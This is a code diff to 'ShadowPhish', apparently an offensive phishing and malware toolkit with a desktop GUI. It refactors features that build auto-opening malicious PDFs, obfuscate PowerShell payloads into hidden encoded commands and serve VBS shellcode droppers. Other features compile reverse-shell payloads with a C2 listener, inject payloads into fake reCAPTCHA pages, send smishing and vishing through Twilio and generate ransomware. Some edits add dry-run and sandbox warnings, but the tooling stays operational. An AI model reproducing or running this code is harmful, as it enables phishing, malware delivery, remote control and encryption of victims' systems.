@@ -20,6 +20,7 @@ if BASE_DIR not in sys.path:
 from frontend.splash_screen import ShadowPhishSplash
 from frontend.theme import apply_dark_theme
 from frontend.diagnostics import startup_guard
+from backend import common
 
 
 
@@ -318,6 +319,10 @@ class DarkThemeApp(QMainWindow):
         self.gsm_audio_browse.clicked.connect(self.select_audio_file)
         gsm_layout.addWidget(self.gsm_audio_browse)
 
+        self.gsm_dryrun_checkbox = QCheckBox("Dry-run (simulate, do NOT actually send)")
+        self.gsm_dryrun_checkbox.setChecked(True)
+        gsm_layout.addWidget(self.gsm_dryrun_checkbox)
+
         # Send button
         self.gsm_send_btn = QPushButton("Send")
         self.gsm_send_btn.clicked.connect(self.send_gsm_action)
@@ -516,75 +521,10 @@ class DarkThemeApp(QMainWindow):
             return
 
         try:
-            filename = "badphish.pdf"
-            with open(filename, "w") as file:
-                file.write('%PDF-1.7\n\n')
-                file.write('1 0 obj\n')
-                file.write('  << /Type /Catalog\n')
-                file.write('     /Pages 2 0 R\n')
-                file.write('  >>\n')
-                file.write('endobj\n\n')
-                file.write('2 0 obj\n')
-                file.write('  << /Type /Pages\n')
-                file.write('     /Kids [3 0 R]\n')
-                file.write('     /Count 1\n')
-                file.write('     /MediaBox [0 0 595 842]\n')
-                file.write('  >>\n')
-                file.write('endobj\n\n')
-                file.write('3 0 obj\n')
-                file.write('  << /Type /Page\n')
-                file.write('     /Parent 2 0 R\n')
-                file.write('     /Resources\n')
-                file.write('      << /Font\n')
-                file.write('          << /F1\n')
-                file.write('              << /Type /Font\n')
-                file.write('                 /Subtype /Type1\n')
-                file.write('                 /BaseFont /Courier\n')
-                file.write('              >>\n')
-                file.write('          >>\n')
-                file.write('      >>\n')
-                file.write('     /Annots [<< /Type /Annot\n')
-                file.write('                 /Subtype /Link\n')
-                file.write('                 /Open true\n')
-                file.write('                 /A 5 0 R\n')
-                file.write('                 /H /N\n')
-                file.write('                 /Rect [0 0 595 842]\n')
-                file.write('              >>]\n')
-                file.write('     /Contents [4 0 R]\n')
-                file.write('  >>\n')
-                file.write('endobj\n\n')
-                file.write('4 0 obj\n')
-                file.write('  << /Length 67 >>\n')
-                file.write('stream\n')
-                file.write('  BT\n')
-                file.write('    /F1 22 Tf\n')
-                file.write('    30 800 Td\n')
-                file.write('    (PDF Blocked: \'Click Here\') Tj\n')
-                file.write('  ET\n')
-                file.write('endstream\n')
-                file.write('endobj\n\n')
-                file.write('5 0 obj\n')
-                file.write('  << /Type /Action\n')
-                file.write('     /S /URI\n')
-                file.write('     /URI (' + host + '/)\n')
-                file.write('  >>\n')
-                file.write('endobj\n\n')
-                file.write('xref\n')
-                file.write('0 6\n')
-                file.write('0000000000 65535 f\n')
-                file.write('0000000010 00000 n\n')
-                file.write('0000000069 00000 n\n')
-                file.write('0000000170 00000 n\n')
-                file.write('0000000629 00000 n\n')
-                file.write('0000000749 00000 n\n')
-                file.write('trailer\n')
-                file.write('  << /Root 1 0 R\n')
-                file.write('     /Size 6\n')
-                file.write('  >>\n')
-                file.write('startxref\n')
-                file.write('854\n')
-                file.write('%%EOF\n')
-
+            common.ensure_dirs()
+            filename = os.path.join(common.OUTPUTS_DIR, "badphish.pdf")
+            with open(filename, "wb") as file:
+                file.write(common.build_pdf(host))
             QMessageBox.information(self, "Success", f"Malicious PDF saved as {filename}!")
 
         except Exception as e:
@@ -703,11 +643,6 @@ End Function'''
 
 
     def generate_ps1(self):
-        import zlib
-        import base64
-        import random
-        import string
-
         raw_code = self.ps_input.toPlainText().strip()
         use_b64 = self.ps_base64_checkbox.isChecked()
         use_vars = self.ps_varsub_checkbox.isChecked()
@@ -720,57 +655,15 @@ End Function'''
             return
 
         try:
-            result = raw_code
-
-            # Variable substitution
-            if use_vars:
-                var_name = ''.join(random.choices(string.ascii_letters, k=8))
-                result = f"${var_name} = \"{result}\"\n"
-
-                if use_iex:
-                    result += f"IEX (${var_name})"
-                else:
-                    result += f"Invoke-Expression (${var_name})"
-
-            # String concatenation
-            if use_concat:
-                chunks = [f'"{c}"' for c in raw_code]
-                joined = '+'.join(chunks)
-                result = f"$cmd = {joined}\n"
-                if use_iex:
-                    result += "IEX ($cmd)"
-                else:
-                    result += "Invoke-Expression ($cmd)"
-
-            # Compression and decompression
-            if use_compress:
-                compressed = zlib.compress(raw_code.encode("utf-8"))
-                compressed_b64 = base64.b64encode(compressed).decode("utf-8")
-                rand1 = ''.join(random.choices(string.ascii_letters, k=8))
-                rand2 = ''.join(random.choices(string.ascii_letters, k=8))
-                rand3 = ''.join(random.choices(string.ascii_letters, k=8))
-                result = f"""
-${rand1} = "{compressed_b64}"
-${rand2} = New-Object IO.MemoryStream(,[Convert]::FromBase64String(${rand1}))
-${rand3} = New-Object IO.Compression.DeflateStream(${rand2}, [IO.Compression.CompressionMode]::Decompress)
-$reader = New-Object IO.StreamReader(${rand3}, [Text.Encoding]::UTF8)
-$cmd = $reader.ReadToEnd()
-"""
-                if use_iex:
-                    result += "IEX ($cmd)"
-                else:
-                    result += "Invoke-Expression ($cmd)"
-
-            # Final Base64 encoding
-            if use_b64:
-                encoded = base64.b64encode(result.encode("utf-16le")).decode("utf-8")
-                result = f"powershell -NoP -NonI -W Hidden -EncodedCommand {encoded}"
-
-            # Save the result
-            with open("payload_obfuscated.ps1", "w", encoding="utf-8") as f:
+            result = common.build_ps1(
+                raw_code, use_b64, use_vars, use_concat, use_iex, use_compress
+            )
+            common.ensure_dirs()
+            filename = os.path.join(common.OUTPUTS_DIR, "payload_obfuscated.ps1")
+            with open(filename, "w", encoding="utf-8") as f:
                 f.write(result)
 
-            QMessageBox.information(self, "Success", "PowerShell script saved as 'payload_obfuscated.ps1'.")
+            QMessageBox.information(self, "Success", f"PowerShell script saved as '{filename}'.")
 
         except Exception as e:
             QMessageBox.critical(self, "Error", f"Error generating PS1:\n{str(e)}")
@@ -781,6 +674,7 @@ $cmd = $reader.ReadToEnd()
         import socketserver
         import threading
         import shutil
+        import functools
         from PySide2.QtWidgets import QInputDialog
 
         path, _ = QFileDialog.getOpenFileName(self, "Select Shellcode (.bin)", "", "BIN Files (*.bin)")
@@ -799,8 +693,8 @@ $cmd = $reader.ReadToEnd()
 
         try:
             # Copy shellcode.bin to the output folder
-            os.makedirs("outputs", exist_ok=True)
-            bin_dest = os.path.join("outputs", "shellcode.bin")
+            common.ensure_dirs()
+            bin_dest = os.path.join(common.OUTPUTS_DIR, "shellcode.bin")
             shutil.copy(path, bin_dest)
 
             # Create the VBS dropper
@@ -818,14 +712,15 @@ If xHttp.Status = 200 Then
 End If
 """
 
-            vbs_path = os.path.join("outputs", "dropper.vbs")
+            vbs_path = os.path.join(common.OUTPUTS_DIR, "dropper.vbs")
             with open(vbs_path, "w", encoding="utf-8") as f:
                 f.write(vbs_code)
 
             # Start the embedded HTTP server to serve the .bin file
             def start_server():
-                os.chdir("outputs")
-                handler = http.server.SimpleHTTPRequestHandler
+                handler = functools.partial(
+                    http.server.SimpleHTTPRequestHandler, directory=common.OUTPUTS_DIR
+                )
                 with socketserver.TCPServer(("", port), handler) as httpd:
                     print(f"[*] HTTP server started at http://0.0.0.0:{port}")
                     httpd.serve_forever()
@@ -846,10 +741,11 @@ End If
         import time
 
         site_name = self.site_selector.currentText().lower()
-        site_path = os.path.join(".sites", site_name)
+        site_path = common.phish_site_path(site_name)
 
-        if not os.path.exists(site_path):
-            QMessageBox.critical(self, "Error", f"The template .sites/{site_name} was not found.")
+        if not site_path:
+            QMessageBox.critical(self, "Error",
+                f"No phishing template for '{site_name}' and no generic fallback available.")
             return
 
         port = random.randint(8000, 8999)
@@ -893,19 +789,10 @@ End If
         import subprocess
         from PySide2.QtWidgets import QInputDialog, QMessageBox
 
-        base_path = ".fake-recaptcha"
-        js_path = os.path.join(base_path, "src", "fakerecaptcha.js")
-        html_path = os.path.join(base_path, "index.html")
-
-        if not os.path.exists(js_path) or not os.path.exists(html_path):
-            QMessageBox.critical(self, "Error", "Files not found in the '.fake-recaptcha' folder.")
-            return
-
         # Get payload from user input
         payload, ok = QInputDialog.getMultiLineText(self, "Payload", "Enter the payload to be copied:")
         if not ok or not payload.strip():
             return
-        payload = payload.strip().replace('"', '\\"')
 
         # OS selection
         systems = ["Windows", "Linux", "macOS"]
@@ -913,47 +800,19 @@ End If
         if not ok or not system:
             return
 
+        # 把 reCAPTCHA 复制到 outputs 预览目录并注入 payload（不污染仓库源文件）
         try:
-            # Replace payload in JavaScript
-            with open(js_path, "r", encoding="utf-8") as f:
-                js_content = f.read()
-
-            new_js = re.sub(r'const payload\s*=\s*`.*?`;', f'const payload = `{payload}`;', js_content, flags=re.DOTALL)
-
-            with open(js_path, "w", encoding="utf-8") as f:
-                f.write(new_js)
-
+            preview_dir = common.build_fake_recaptcha(payload, system)
         except Exception as e:
-            QMessageBox.critical(self, "Error", f"Failed to modify JS:\n{str(e)}")
+            QMessageBox.critical(self, "Error", f"Failed to build recaptcha:\n{str(e)}")
             return
 
-        try:
-            # Modify index.html to store selected OS in localStorage
-            with open(html_path, "r", encoding="utf-8") as f:
-                html = f.read()
-
-            if "localStorage.setItem" not in html:
-                html = html.replace(
-                    '<script src="src/fakerecaptcha.js"></script>',
-                    f'<script>localStorage.setItem("os", "{system.lower()}");</script>\n<script src="src/fakerecaptcha.js"></script>'
-                )
-            else:
-                html = re.sub(r'localStorage\.setItem\("os", "[^"]*"\);',
-                              f'localStorage.setItem("os", "{system.lower()}");', html)
-
-            with open(html_path, "w", encoding="utf-8") as f:
-                f.write(html)
-
-        except Exception as e:
-            QMessageBox.critical(self, "Error", f"Failed to modify HTML:\n{str(e)}")
-            return
-
-        # Start PHP server
+        # Start PHP server (serves the preview copy, not the tracked source)
         try:
             port = random.randint(8100, 8999)
             subprocess.Popen(
                 ["php", "-S", f"0.0.0.0:{port}"],
-                cwd=base_path,
+                cwd=preview_dir,
                 stdout=subprocess.DEVNULL,
                 stderr=subprocess.DEVNULL
             )
@@ -987,7 +846,8 @@ End If
 
         def run_voice():
             asyncio.run(generate_cloned_voice(text, selected_voice))
-            self.deepvoice_status.setText("✅ Voice generated successfully: cloned_voice.mp3")
+            QTimer.singleShot(0, lambda: self.deepvoice_status.setText(
+                "✅ Voice generated successfully: cloned_voice.mp3"))
 
         threading.Thread(target=run_voice).start()
 
@@ -1027,12 +887,15 @@ End If
                 result = subprocess.run(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
 
                 if result.returncode == 0:
-                    self.deepfake_status.setText(f"✅ Deepfake successfully generated: {output_path}")
+                    QTimer.singleShot(0, lambda: self.deepfake_status.setText(
+                        f"✅ Deepfake successfully generated: {output_path}"))
                 else:
-                    self.deepfake_status.setText(f"❌ Error generating deepfake:\n{result.stderr}")
+                    QTimer.singleShot(0, lambda: self.deepfake_status.setText(
+                        f"❌ Error generating deepfake:\n{result.stderr}"))
 
             except Exception as e:
-                self.deepfake_status.setText(f"Unexpected error: {str(e)}")
+                QTimer.singleShot(0, lambda: self.deepfake_status.setText(
+                    f"Unexpected error: {str(e)}"))
 
         threading.Thread(target=execute, daemon=True).start()
 
@@ -1045,8 +908,20 @@ End If
             QMessageBox.warning(self, "Error", "Please enter both IP and Port.")
             return
 
+        if not port.isdigit():
+            QMessageBox.warning(self, "Error", "Port must be a number.")
+            return
+        port = int(port)
+
+        # 安全：默认只绑本地；绑定全网地址时明确警告
+        if ip in ("0.0.0.0", ""):
+            QMessageBox.warning(self, "Warning",
+                "Listener will bind to 127.0.0.1 (local only) for safety.\n"
+                "Binding 0.0.0.0 exposes the shell to the whole network.")
+            ip = "127.0.0.1"
+
         try:
-            os.makedirs("payloads", exist_ok=True)
+            common.ensure_dirs()
 
             if target_os == "Windows":
                 filename = "payloads/payload_windows.c"
@@ -1078,7 +953,7 @@ int main() {{
 }}'''
                 with open(filename, "w") as f:
                     f.write(payload_code)
-                compile_cmd = f"x86_64-w64-mingw32-gcc {filename} -o {exe_name} -lws2_32"
+                compile_cmd = ["x86_64-w64-mingw32-gcc", filename, "-o", exe_name, "-lws2_32"]
 
             elif target_os == "Linux":
                 filename = "payloads/payload_linux.c"
@@ -1112,7 +987,7 @@ int main() {{
 }}'''
                 with open(filename, "w") as f:
                     f.write(payload_code)
-                compile_cmd = f"gcc {filename} -o {exe_name}"
+                compile_cmd = ["gcc", filename, "-o", exe_name]
 
             elif target_os == "macOS":
                 filename = "payloads/payload_macos.c"
@@ -1146,10 +1021,10 @@ int main() {{
 }}'''
                 with open(filename, "w") as f:
                     f.write(payload_code)
-                compile_cmd = f"clang {filename} -o {exe_name}"
+                compile_cmd = ["clang", filename, "-o", exe_name]
 
-            # Compilation
-            result = subprocess.run(compile_cmd, shell=True, capture_output=True, text=True)
+            # Compilation (list form, no shell=True -> 无命令注入面)
+            result = subprocess.run(compile_cmd, capture_output=True, text=True)
             if result.returncode == 0:
                 QMessageBox.information(self, "Success", "Payload compiled successfully.")
                 
@@ -1158,7 +1033,7 @@ int main() {{
                 self.update_default_commands(selected_platform)
                 
                 # ✅ Start the listener
-                self.start_listener(ip, int(port))
+                self.start_listener(ip, port)
             else:
                 QMessageBox.critical(self, "Error", f"Compilation error:\n{result.stderr}")
 
@@ -1172,14 +1047,14 @@ int main() {{
             self.listener_socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
             self.listener_socket.bind((ip, port))
             self.listener_socket.listen(1)
-            self.c2_terminal.append("[+] Waiting for connection...")
+            QTimer.singleShot(0, lambda: self.c2_terminal.append("[+] Waiting for connection..."))
             self.client_socket, addr = self.listener_socket.accept()
-            self.c2_terminal.append(f"[+] Connected to: {addr}\n")
+            QTimer.singleShot(0, lambda a=addr: self.c2_terminal.append(f"[+] Connected to: {a}\n"))
             while True:
                 try:
                     output = self.client_socket.recv(4096).decode(errors='ignore')
                     if output:
-                        self.c2_terminal.append(output)
+                        QTimer.singleShot(0, lambda o=output: self.c2_terminal.append(o))
                 except:
                     break
 
@@ -1220,9 +1095,21 @@ int main() {{
         if file_path:
             self.gsm_audio_path.setText(file_path)
 
+    def _local_ip(self):
+        import socket
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect(("8.8.8.8", 80))
+            return s.getsockname()[0]
+        except Exception:
+            return "127.0.0.1"
+        finally:
+            s.close()
+
     def send_gsm_action(self):
         from twilio.rest import Client
         import os
+        import random
 
         sid = self.twilio_sid_input.text().strip()
         token = self.twilio_token_input.text().strip()
@@ -1231,6 +1118,7 @@ int main() {{
         action_type = self.gsm_type_selector.currentText()
         message = self.gsm_msg_input.toPlainText().strip()
         audio_url = self.gsm_audio_path.text().strip()
+        dry_run = self.gsm_dryrun_checkbox.isChecked()
 
         if not sid or not token or not from_number:
             QMessageBox.warning(self, "Error", "Please fill in Twilio credentials (SID, Token, and From Number).")
@@ -1238,6 +1126,17 @@ int main() {{
 
         if not to_number:
             QMessageBox.warning(self, "Error", "Please enter the destination phone number.")
+            return
+
+        # Dry-run：只预览，不真正发送 / 不产生费用
+        if dry_run:
+            preview = (f"[DRY-RUN] 不会真正发送，也不产生费用\n"
+                       f"  类型: {action_type}\n  发件人: {from_number}\n  收件人: {to_number}\n")
+            if "Smishing" in action_type:
+                preview += f"  短信内容: {message or '(空)'}\n"
+            else:
+                preview += f"  音频: {audio_url or '(空)'}\n"
+            self.gsm_status.setText(preview)
             return
 
         try:
@@ -1256,20 +1155,29 @@ int main() {{
                 self.gsm_status.setText(f"✅ SMS successfully sent! SID: {msg_response.sid}")
 
             elif "Vishing" in action_type:
-                if audio_url.startswith("http"):
-                    call = client.calls.create(
-                        twiml=f'<Response><Play>{audio_url}</Play></Response>',
-                        from_=from_number,
-                        to=to_number
-                    )
-                    self.gsm_status.setText(f"📞 Call successfully started! SID: {call.sid}")
-                else:
-                    QMessageBox.warning(
-                        self,
-                        "Error",
-                        "Please provide a valid audio URL for the call (e.g., https://.../audio.mp3)"
-                    )
-                    return
+                resolved_url = audio_url
+                if not audio_url.startswith("http"):
+                    if os.path.exists(audio_url):
+                        # 本地音频：起临时 HTTP 服务托管，供 Twilio <Play> 拉取
+                        import http.server, socketserver, functools, threading
+                        srv_port = random.randint(9000, 9999)
+                        directory = os.path.dirname(audio_url) or "."
+                        handler = functools.partial(
+                            http.server.SimpleHTTPRequestHandler, directory=directory)
+                        srv = socketserver.TCPServer(("", srv_port), handler)
+                        threading.Thread(target=srv.serve_forever, daemon=True).start()
+                        resolved_url = f"http://{self._local_ip()}:{srv_port}/{os.path.basename(audio_url)}"
+                    else:
+                        QMessageBox.warning(self, "Error",
+                            "请提供有效音频 URL（https://...）或已存在的本地音频文件。")
+                        return
+
+                call = client.calls.create(
+                    twiml=f'<Response><Play>{resolved_url}</Play></Response>',
+                    from_=from_number,
+                    to=to_number
+                )
+                self.gsm_status.setText(f"📞 Call successfully started! SID: {call.sid}")
 
         except Exception as e:
             QMessageBox.critical(self, "Error", f"Failed to send:\n{str(e)}")
@@ -1310,8 +1218,13 @@ int main() {{
             self.apt_status.setText("❌ Error: Unrecognized APT.")
 
     def generate_lnk_malware(self):
-        import pythoncom
-        from win32com.client import Dispatch
+        try:
+            import pythoncom
+            from win32com.client import Dispatch
+        except ImportError:
+            QMessageBox.critical(self, "Error",
+                "pywin32 未安装（此功能仅 Windows 可用）。\n请运行: pip install pywin32")
+            return
 
         target = self.lnk_payload_input.text().strip()
         name = self.lnk_name_input.text().strip()
@@ -1373,7 +1286,7 @@ int main() {{
             with open(file_path, "rb") as f:
                 b64_data = base64.b64encode(f.read()).decode()
 
-            if mode == "Click the Image":
+            if mode == "Click on Image":
                 html_template = f"""<!DOCTYPE html>
 <html lang="en">
 <head>
@@ -1454,8 +1367,8 @@ int main() {{
 </body>
 </html>"""
 
-            os.makedirs("outputs", exist_ok=True)
-            html_path = os.path.join("outputs", "html_smuggling.html")
+            common.ensure_dirs()
+            html_path = os.path.join(common.OUTPUTS_DIR, "html_smuggling.html")
             with open(html_path, "w", encoding="utf-8") as f:
                 f.write(html_template)
 
@@ -1604,25 +1517,42 @@ int main(int argc, char* argv[]) {{
     return 0;
 }}'''
 
-        # Save the encryptor source code
-        with open(encryptor_path, "w") as f:
-            f.write(base_code)
-
-        # Save the decryptor (same logic, just labeled differently)
-        with open(decryptor_path, "w") as f:
-            f.write(f"// DECRYPTOR {name} - Platform: {target_os} - Key: {key_text}\n")
-            f.write(base_code)
-
-        # Compilation
-        compiler = "x86_64-w64-mingw32-gcc" if target_os == "Windows" else "gcc"
-        compile_cmd = f"{compiler} {encryptor_path} -o {exe_path}"
-
+        # 生成源码（解密器不再明文落盘密钥；默认目标为 sandbox/）
         try:
-            result = subprocess.run(compile_cmd, shell=True, capture_output=True, text=True)
+            common.ensure_dirs()
+            enc_src, enc_file = common.build_ransomware_source(
+                name, key_text, cipher_type, target_os, mode="encrypt")
+            dec_src, dec_file = common.build_ransomware_source(
+                name, key_text, cipher_type, target_os, mode="decrypt")
+            enc_path = os.path.join(common.SIM_RANSOMWARE_DIR, enc_file)
+            dec_path = os.path.join(common.SIM_RANSOMWARE_DIR, dec_file)
+            with open(enc_path, "w") as f:
+                f.write(enc_src)
+            with open(dec_path, "w") as f:
+                f.write(dec_src)
+
+            reply = QMessageBox.warning(
+                self, "确认",
+                "⚠️ 这是模拟器，生成的程序会加密你传入的文件夹。\n"
+                "仅限在 sandbox/ 目录内测试，切勿对真实数据运行。\n"
+                f"加密源码: {enc_path}\n解密源码: {dec_path}\n是否继续编译？",
+                QMessageBox.Yes | QMessageBox.No)
+            if reply != QMessageBox.Yes:
+                return
+
+            compiler = "x86_64-w64-mingw32-gcc" if target_os == "Windows" else "gcc"
+            exe_path = os.path.join(common.SIM_RANSOMWARE_DIR,
+                                    f"{name}_{target_os.lower()}.exe" if target_os == "Windows"
+                                    else f"{name}_{target_os.lower()}")
+            result = subprocess.run([compiler, enc_path, "-o", exe_path],
+                                    capture_output=True, text=True)
             if result.returncode == 0:
-                QMessageBox.information(self, "Success", f"✅ {target_os} ransomware generated successfully at:\n{exe_path}")
+                QMessageBox.information(self, "Success",
+                    f"✅ {target_os} simulator compiled:\n{exe_path}\n"
+                    f"(Decryptor source: {dec_path})")
             else:
-                QMessageBox.warning(self, "Warning", f"⚠️ Source code generated, but compilation failed:\n{result.stderr}")
+                QMessageBox.warning(self, "Warning",
+                    f"⚠️ 源码已生成，但编译失败:\n{result.stderr}")
         except Exception as e:
             QMessageBox.warning(self, "Error", f"Compilation error: {str(e)}")
 
@@ -1745,19 +1675,26 @@ int main(int argc, char* argv[]) {{
     return 0;
 }}'''
 
-        # Save C code to file
-        with open(decryptor_path, "w") as f:
-            f.write(code)
-
-        compiler = "x86_64-w64-mingw32-gcc" if os_target == "Windows" else "gcc"
-        compile_cmd = f"{compiler} {decryptor_path} -o {exe_path}"
-
+        # 生成解密器源码（密钥不落盘）
         try:
-            result = subprocess.run(compile_cmd, shell=True, capture_output=True, text=True)
+            common.ensure_dirs()
+            dec_src, dec_file = common.build_ransomware_source(
+                name, key_text, cipher_type, os_target, mode="decrypt")
+            dec_path = os.path.join(common.SIM_RANSOMWARE_DIR, dec_file)
+            with open(dec_path, "w") as f:
+                f.write(dec_src)
+            compiler = "x86_64-w64-mingw32-gcc" if os_target == "Windows" else "gcc"
+            exe_path = os.path.join(common.SIM_RANSOMWARE_DIR,
+                                    f"{name}_decryptor_{os_target.lower()}.exe" if os_target == "Windows"
+                                    else f"{name}_decryptor_{os_target.lower()}")
+            result = subprocess.run([compiler, dec_path, "-o", exe_path],
+                                    capture_output=True, text=True)
             if result.returncode == 0:
-                QMessageBox.information(self, "Success", f"✅ Decryptor for {os_target} generated: {exe_path}")
+                QMessageBox.information(self, "Success",
+                    f"✅ Decryptor for {os_target} generated: {exe_path}")
             else:
-                QMessageBox.warning(self, "Warning", f"⚠️ Source code created, but failed to compile:\n{result.stderr}")
+                QMessageBox.warning(self, "Warning",
+                    f"⚠️ Source code created, but failed to compile:\n{result.stderr}")
         except Exception as e:
             QMessageBox.critical(self, "Error", f"Compilation error: {str(e)}")
 
